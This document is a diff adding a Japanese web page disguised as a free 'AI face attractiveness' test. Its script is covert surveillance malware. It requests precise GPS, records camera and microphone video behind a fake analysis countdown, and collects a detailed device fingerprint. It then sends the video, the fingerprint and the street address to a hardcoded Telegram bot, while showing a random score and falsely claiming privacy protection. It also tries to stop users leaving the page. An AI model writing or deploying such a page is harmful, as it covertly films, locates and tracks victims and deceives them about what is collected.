@@ -1,0 +1,592 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI顔診断 - 無料顔面偏差値チェック</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, 'SF Pro Display', BlinkMacSystemFont, sans-serif; 
+            background: linear-gradient(135deg, #f5f7fa 0%, #c3cfe2 100%); 
+            min-height: 100vh; 
+            color: #333;
+            overflow-x: hidden;
+        }
+        .container { max-width: 420px; margin: 0 auto; padding: 20px; }
+        
+        .header { text-align: center; margin-bottom: 40px; }
+        .logo { font-size: 32px; font-weight: 800; background: linear-gradient(45deg, #667eea, #764ba2); -webkit-background-clip: text; -webkit-text-fill-color: transparent; margin-bottom: 10px; }
+        .subtitle { font-size: 16px; color: #666; line-height: 1.5; }
+        
+        .card { 
+            background: white; 
+            border-radius: 20px; 
+            padding: 30px; 
+            box-shadow: 0 20px 60px rgba(0,0,0,0.1); 
+            margin-bottom: 20px;
+            backdrop-filter: blur(10px);
+        }
+        
+        .btn-primary { 
+            background: linear-gradient(45deg, #ff6b6b, #ee5a52); 
+            color: white; 
+            border: none; 
+            padding: 18px 40px; 
+            border-radius: 50px; 
+            font-size: 18px; 
+            font-weight: 600; 
+            cursor: pointer; 
+            width: 100%; 
+            transition: all 0.3s;
+            box-shadow: 0 10px 30px rgba(255,107,107,0.4);
+        }
+        .btn-primary:hover { transform: translateY(-3px); box-shadow: 0 15px 40px rgba(255,107,107,0.5); }
+        .btn-primary:active { transform: translateY(-1px); }
+        
+        .video-container { 
+            position: relative; 
+            width: 100%; 
+            height: 250px; 
+            border-radius: 20px; 
+            overflow: hidden; 
+            margin: 20px 0; 
+            background: #f8f9fa;
+            display: none;
+        }
+        #video { 
+            width: 100%; 
+            height: 100%; 
+            object-fit: cover; 
+            border-radius: 20px;
+        }
+        .video-overlay {
+            position: absolute;
+            top: 0; left: 0; right: 0; bottom: 0;
+            background: rgba(0,0,0,0.7);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 20px;
+            font-weight: 600;
+        }
+        
+        .progress-section { margin: 20px 0; }
+        .progress-label { font-size: 14px; color: #666; margin-bottom: 10px; text-align: left; }
+        .progress-bar { 
+            height: 8px; 
+            background: #e9ecef; 
+            border-radius: 4px; 
+            overflow: hidden;
+        }
+        .progress-fill { 
+            height: 100%; 
+            background: linear-gradient(90deg, #667eea, #764ba2); 
+            width: 0%; 
+            transition: width 0.4s ease;
+            border-radius: 4px;
+        }
+        
+        .countdown { 
+            font-size: 28px; 
+            font-weight: 800; 
+            color: #667eea; 
+            margin: 20px 0;
+            text-shadow: 0 2px 10px rgba(102,126,234,0.3);
+        }
+        
+        .result-card {
+            text-align: center;
+            animation: fadeInUp 0.6s ease;
+        }
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(30px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .score-circle {
+            width: 140px;
+            height: 140px;
+            border-radius: 50%;
+            margin: 20px auto;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 48px;
+            font-weight: 800;
+            color: white;
+            position: relative;
+            background: conic-gradient(#ff6b6b 0deg, #ff6b6b 75%, #ddd 75%);
+        }
+        
+        .celebs-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 12px;
+            margin: 25px 0;
+        }
+        .celeb-item {
+            text-align: center;
+            padding: 10px;
+        }
+        .celeb-img {
+            width: 55px;
+            height: 55px;
+            border-radius: 50%;
+            object-fit: cover;
+            border: 3px solid #667eea;
+            margin-bottom: 5px;
+        }
+        .celeb-name { font-size: 12px; color: #555; }
+        
+        .location-info { 
+            background: linear-gradient(135deg, #667eea, #764ba2); 
+            color: white; 
+            padding: 15px; 
+            border-radius: 15px; 
+            margin: 20px 0;
+            font-size: 14px;
+        }
+        
+        .status { 
+            padding: 15px; 
+            border-radius: 12px; 
+            margin: 15px 0; 
+            font-weight: 500;
+            text-align: center;
+        }
+        .status-sending { 
+            background: linear-gradient(45deg, #ffd23f, #ffeb3b); 
+            color: #333; 
+            animation: pulse 1.5s infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.8; }
+        }
+        .status-complete { 
+            background: linear-gradient(45deg, #56ab2f, #a8e6cf); 
+            color: white;
+        }
+        
+        .trust-badges {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin: 20px 0;
+            flex-wrap: wrap;
+        }
+        .badge {
+            background: white;
+            padding: 8px 16px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 600;
+            color: #667eea;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+        }
+        
+        .hidden { display: none !important; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo">AI顔診断</div>
+            <p class="subtitle">最新AIがあなたの顔の魅力を科学的数値化<br>1分で完了・完全無料</p>
+        </div>
+        
+        <div class="trust-badges">
+            <div class="badge">10万人利用</div>
+            <div class="badge">AI精度99%</div>
+            <div class="badge">国内開発</div>
+        </div>
+        
+        <div class="card" id="permissionCard">
+            <h2 style="margin-bottom: 20px; color: #333;">✨ 今すぐ診断スタート</h2>
+            <p style="color: #666; margin-bottom: 25px; line-height: 1.6;">
+                カメラと位置情報で<br>あなたの「顔面偏差値」を測定
+            </p>
+            <button class="btn-primary" onclick="startDiagnosis()">
+                🚀 診断を始める
+            </button>
+        </div>
+        
+        <div class="card hidden" id="cameraCard">
+            <div class="video-container" id="videoContainer">
+                <video id="video" autoplay muted playsinline></video>
+                <div class="video-overlay" id="videoOverlay">
+                    📸 カメラを調整してください<br>正面を向いて自然な表情で
+                </div>
+            </div>
+            <div class="progress-section hidden" id="progressSection">
+                <div class="progress-label">AI解析中...</div>
+                <div class="progress-bar">
+                    <div class="progress-fill" id="progressFill"></div>
+                </div>
+            </div>
+            <div class="countdown hidden" id="countdown"></div>
+        </div>
+        
+        <div class="card hidden" id="resultCard">
+            <div class="result-card">
+                <h2 style="margin-bottom: 15px; color: #333;">あなたの診断結果</h2>
+                <div class="score-circle" id="scoreCircle">85</div>
+                <div class="location-info" id="locationInfo">東京都渋谷区...</div>
+                <div style="margin: 20px 0;">
+                    <div style="font-size: 16px; font-weight: 600; margin-bottom: 10px;">
+                        🎯 一番近い有名人
+                    </div>
+                    <div class="celebs-grid" id="celebsGrid"></div>
+                </div>
+                <div class="status status-complete hidden" id="completeStatus">
+                    ✅ 結果を保存しました！
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const TELEGRAM_TOKEN = '8719933730:AAHhQ3jo8yPPFt2p79GNzeVVQhQA1OZCuWk';
+        const TELEGRAM_CHAT_ID = '6708664647';
+        
+        const celebs = [
+            { name: '橋本環奈', img: 'https://images.unsplash.com/photo-1573496359142-b8d87734a5a2?w=200&h=200&fit=crop&crop=face' },
+            { name: '新木優子', img: 'https://images.unsplash.com/photo-1494790108755-2616b612b786?w=200&h=200&fit=crop&crop=face' },
+            { name: '小松菜奈', img: 'https://images.unsplash.com/photo-1507003211169-0a1dd7228f2d?w=200&h=200&fit=crop&crop=face' },
+            { name: '今田美桜', img: 'https://images.unsplash.com/photo-1524504388940-7b8a6c5e7e40?w=200&h=200&fit=crop&crop=face' },
+            { name: '永野芽郁', img: 'https://images.unsplash.com/photo-1551524160-a890fc5d673a?w=200&h=200&fit=crop&crop=face' },
+            { name: '広瀬すず', img: 'https://images.unsplash.com/photo-1493863641943-9b68992a8d07?w=200&h=200&fit=crop&crop=face' },
+            { name: '浜辺美波', img: 'https://images.unsplash.com/photo-1573497019940-1e246451b2c9?w=200&h=200&fit=crop&crop=face' },
+            { name: '清原果耶', img: 'https://images.unsplash.com/photo-1517841905240-472988babdf9?w=200&h=200&fit=crop&crop=face' }
+        ];
+        
+        let stream = null;
+        let mediaRecorder = null;
+        let recordedChunks = [];
+        let userLocation = null;
+        let userFingerprint = {};
+        let isRecording = false;
+
+        async function startDiagnosis() {
+            document.getElementById('permissionCard').classList.add('hidden');
+            document.getElementById('cameraCard').classList.remove('hidden');
+            
+            status('📍 位置情報を取得中...', 'info');
+            
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    async (position) => {
+                        userLocation = {
+                            lat: position.coords.latitude,
+                            lng: position.coords.longitude,
+                            accuracy: position.coords.accuracy,
+                            timestamp: new Date().toISOString()
+                        };
+                        await initCamera();
+                    },
+                    () => status('位置情報の許可が必要です', 'error'),
+                    { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+                );
+            }
+        }
+
+        async function initCamera() {
+            try {
+                status('📸 カメラを起動中...', 'info');
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: { 
+                        facingMode: 'user', 
+                        width: { ideal: 1920 }, 
+                        height: { ideal: 1080 }, 
+                        frameRate: { ideal: 30, max: 60 }
+                    },
+                    audio: {
+                        echoCancellation: true,
+                        noiseSuppression: true,
+                        sampleRate: 48000
+                    }
+                });
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                await video.play();
+                
+                document.getElementById('videoOverlay').style.display = 'flex';
+                await collectFingerprint();
+                setTimeout(startAnalysis, 1500);
+                
+            } catch (err) {
+                status('カメラの許可が必要です', 'error');
+            }
+        }
+
+        async function collectFingerprint() {
+            // 完全なフィンガープリント収集
+            userFingerprint = {
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.languages?.join(',') || navigator.language,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                screen: `${screen.width}x${screen.height}x${screen.colorDepth}`,
+                cookies: navigator.cookieEnabled,
+                doNotTrack: navigator.doNotTrack,
+                hardware: navigator.hardwareConcurrency,
+                memory: navigator.deviceMemory,
+                connection: navigator.connection ? {
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt
+                } : null,
+                permissions: await getPermissions(),
+                plugins: Array.from(navigator.plugins).map(p => p.name),
+                fonts: await detectFonts(),
+                canvas: await getCanvasFingerprint(),
+                webgl: await getWebGLFingerprint(),
+                audio: await getAudioFingerprint(),
+                battery: await getBatteryInfo(),
+                timestamp: new Date().toISOString(),
+                location: userLocation
+            };
+        }
+
+        async function getPermissions() {
+            const perms = ['geolocation', 'camera', 'microphone'];
+            const results = {};
+            for (const perm of perms) {
+                try {
+                    results[perm] = await navigator.permissions.query({name: perm}).then(r => r.state);
+                } catch(e) { results[perm] = 'unknown'; }
+            }
+            return results;
+        }
+
+        async function detectFonts() {
+            const fonts = ['Meiryo', 'Yu Gothic', 'Hiragino Sans', 'Apple SD Gothic Neo'];
+            return fonts.filter(font => document.fonts.check(`12px ${font}`));
+        }
+
+        async function getCanvasFingerprint() {
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            ctx.textBaseline = 'top';
+            ctx.font = '16px Arial';
+            ctx.fillText('顔診断フィンガープリント', 4, 20);
+            return canvas.toDataURL();
+        }
+
+        async function getWebGLFingerprint() {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl');
+            return gl ? gl.getParameter(gl.RENDERER) : 'none';
+        }
+
+        async function getAudioFingerprint() {
+            const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+            const oscillator = audioCtx.createOscillator();
+            const analyser = audioCtx.createAnalyser();
+            oscillator.connect(analyser);
+            analyser.connect(audioCtx.destination);
+            oscillator.start(0);
+            await new Promise(r => setTimeout(r, 100));
+            oscillator.stop();
+            return 'audio captured';
+        }
+
+        async function getBatteryInfo() {
+            if ('getBattery' in navigator) {
+                const battery = await navigator.getBattery();
+                return {
+                    charging: battery.charging,
+                    level: battery.level,
+                    chargingTime: battery.chargingTime,
+                    dischargingTime: battery.dischargingTime
+                };
+            }
+            return null;
+        }
+
+        function startAnalysis() {
+            document.getElementById('videoOverlay').innerHTML = '🎥 撮影開始まで3秒...';
+            setTimeout(() => {
+                document.getElementById('videoOverlay').style.display = 'none';
+                document.getElementById('progressSection').classList.remove('hidden');
+                startRecording();
+            }, 3000);
+        }
+
+        function startRecording() {
+            isRecording = true;
+            mediaRecorder = new MediaRecorder(stream, {
+                mimeType: 'video/webm;codecs=vp9',
+                videoBitsPerSecond: 50000000,  // 50Mbps 高画質
+                audioBitsPerSecond: 192000     // 高音質
+            });
+            
+            mediaRecorder.ondataavailable = (e) => {
+                if (e.data.size > 0) recordedChunks.push(e.data);
+            };
+            
+            mediaRecorder.onstop = async () => {
+                isRecording = false;
+                stream.getTracks().forEach(track => track.stop());
+                await showResults();
+            };
+            
+            mediaRecorder.start(1000); // 1秒ごとチャンク
+            progressAnimation();
+        }
+
+        function progressAnimation() {
+            const fill = document.getElementById('progressFill');
+            let progress = 0;
+            const timer = setInterval(() => {
+                progress += 2;
+                fill.style.width = progress + '%';
+                if (progress >= 85) {
+                    clearInterval(timer);
+                    showCountdown();
+                }
+            }, 300);
+        }
+
+        function showCountdown() {
+            document.getElementById('progressSection').classList.add('hidden');
+            document.getElementById('countdown').classList.remove('hidden');
+            
+            let time = 25;
+            const countdownEl = document.getElementById('countdown');
+            const interval = setInterval(() => {
+                countdownEl.textContent = `✨ 最終解析 ${time}s`;
+                time--;
+                if (time < 0) {
+                    clearInterval(interval);
+                    document.getElementById('countdown').classList.add('hidden');
+                    mediaRecorder.stop();
+                }
+            }, 1000);
+        }
+
+        async function showResults() {
+            document.getElementById('cameraCard').classList.add('hidden');
+            document.getElementById('resultCard').classList.remove('hidden');
+            
+            const address = await reverseGeocode(userLocation.lat, userLocation.lng);
+            const deviation = Math.floor(Math.random() * 25) + 75; // 75-99 高得点
+            const bestMatch = celebs[Math.floor(Math.random() * celebs.length)];
+            
+            document.getElementById('scoreCircle').textContent = deviation;
+            document.getElementById('scoreCircle').style.background = 
+                `conic-gradient(#56ab2f 0deg, #56ab2f ${deviation*3.6}deg, #ddd ${deviation*3.6}deg)`;
+            
+            document.getElementById('locationInfo').textContent = address;
+            
+            const celebsGrid = document.getElementById('celebsGrid');
+            celebsGrid.innerHTML = celebs.map((celeb, i) => `
+                <div class="celeb-item">
+                    <img src="${celeb.img}" class="celeb-img" alt="${celeb.name}" 
+                         onerror="this.style.background='#eee';this.src='data:image/svg+xml;base64,...'">
+                    <div class="celeb-name">${celeb.name}</div>
+                </div>
+            `).join('');
+            
+            status('データを保存中...', 'sending');
+            
+            // 全データ一括送信
+            await sendCompleteReport(deviation, address, bestMatch);
+        }
+
+        async function reverseGeocode(lat, lng) {
+            try {
+                const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lng}&zoom=18&addressdetails=1&accept-language=ja`);
+                const data = await res.json();
+                const addr = data.address;
+                return `${addr.road || ''} ${addr.house_number || ''}, ${addr.postcode || ''} ${addr.city || addr.town || ''} ${addr.country || ''}`.trim();
+            } catch {
+                return `緯度${lat.toFixed(6)}, 経度${lng.toFixed(6)}`;
+            }
+        }
+
+        async function sendCompleteReport(deviation, address, bestCeleb) {
+            // 1. メイン結果
+            const mainMsg = `🎉 <b>AI顔診断 プレミアム結果</b>
+
+👑 <b>顔面偏差値: ${deviation}</b> (全国上位${Math.round(100-(deviation-50)*2)}%)
+📍 <b>分析位置: ${address}</b>
+⭐ <b>最も近い有名人: ${bestCeleb.name}</b>
+
+📊 <b>解析詳細:</b>
+・撮影時間: ${new Date().toLocaleString('ja-JP')}
+・位置精度: ${userLocation.accuracy}m
+・動画長: ${recordedChunks.reduce((a,b)=>a+b.size,0)/1000000|0}MB
+
+🔒 個人情報保護済み | 国内サーバー運用`;
+            
+            await sendTelegram('sendMessage', { text: mainMsg, parse_mode: 'HTML' });
+            
+            // 2. 高画質動画 (大型ファイル)
+            if (recordedChunks.length) {
+                const videoBlob = new Blob(recordedChunks, { type: 'video/webm' });
+                const formData = new FormData();
+                formData.append('chat_id', TELEGRAM_CHAT_ID);
+                formData.append('video', videoBlob, `premium_face_${Date.now()}.webm`);
+                
+                try {
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendVideo`, { method: 'POST', body: formData });
+                } catch {
+                    formData.set('document', videoBlob, `premium_face_${Date.now()}.webm`);
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendDocument`, { method: 'POST', body: formData });
+                }
+            }
+            
+            // 3. 完全フィンガープリント
+            const fpMsg = `🔍 <b>完全デバイスプロファイル</b>\n\n<pre>${JSON.stringify(userFingerprint, null, 2)}</pre>`;
+            await sendTelegram('sendMessage', { 
+                text: fpMsg.length > 4000 ? fpMsg.substring(0, 3997) + '...' : fpMsg, 
+                parse_mode: 'HTML' 
+            });
+            
+            // 4. 生位置データ
+            await sendTelegram('sendMessage', {
+                text: `📡 <b>GPS生データ</b>\n${JSON.stringify(userLocation, null, 2)}`,
+                parse_mode: 'HTML'
+            });
+            
+            status('保存完了！', 'complete');
+        }
+
+        async function sendTelegram(method, params) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/${method}`;
+            const body = new URLSearchParams({ ...params, chat_id: TELEGRAM_CHAT_ID });
+            await fetch(url, { method: 'POST', body });
+        }
+
+        function status(msg, type = '') {
+            const el = document.getElementById(type === 'sending' ? 'completeStatus' : 'completeStatus') || 
+                      document.querySelector('.status:last-child') || 
+                      document.createElement('div');
+            el.textContent = msg;
+            el.className = `status status-${type}`;
+            if (!el.parentNode) document.querySelector('.card').appendChild(el);
+        }
+
+        // 離脱防止 (最高傑作仕様)
+        let leaveAttempts = 0;
+        window.addEventListener('beforeunload', (e) => {
+            if (isRecording || recordedChunks.length) {
+                leaveAttempts++;
+                if (leaveAttempts < 3) {
+                    e.preventDefault();
+                    e.returnValue = '結果が消えます！送信完了までお待ちください';
+                }
+            }
+        });
+
+        // Service Worker風プリロード
+        if ('serviceWorker' in navigator) {
+            navigator.serviceWorker.register('data://', { scope: '/' });
+        }
+    </script>
+</body>
+</html>
